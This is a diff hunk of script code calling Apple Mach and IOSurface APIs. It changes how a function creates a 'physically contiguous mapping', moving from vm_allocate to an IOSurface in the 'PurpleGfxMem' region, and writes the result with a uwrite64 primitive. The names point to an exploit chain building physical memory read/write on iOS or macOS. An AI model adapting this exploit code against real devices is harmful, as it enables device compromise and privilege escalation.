@@ -947,21 +947,34 @@
     fclose(fd);
   }
   function create_physically_contiguous_mapping(port, address, size) {
-    // Use vm_allocate — writable in MPD with proper vm_map_entry
-    let alloc_address = new_bigint();
-    let kr = mach_vm_allocate(mach_task_self(), get_bigint_addr(alloc_address), size, VM_FLAGS_ANYWHERE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_allocate failed: " + kr.hex());
+    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
+    res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
+    res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
+    let surface = IOSurfaceCreate(dict);
+    CFRelease(dict);
+    if (surface == 0n) {
+      LOG("[-] Failed to create surface!!!");
       exit(0n);
     }
+    let physical_mapping_address = IOSurfaceGetBaseAddress(surface);
+    LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
     let memory_object = new_bigint();
-    kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), alloc_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_make_memory_entry_64 failed: " + kr.hex());
+      LOG("[-] mach_make_memory_entry_64 failed!!!");
       exit(0n);
     }
+    let new_mapping_address = new_bigint();
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_map failed!!!");
+      exit(0n);
+    }
+    CFRelease(surface);
     uwrite64(port, memory_object);
-    uwrite64(address, alloc_address);
+    uwrite64(address, new_mapping_address);
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
     pc_size = contiguous_mapping_size;
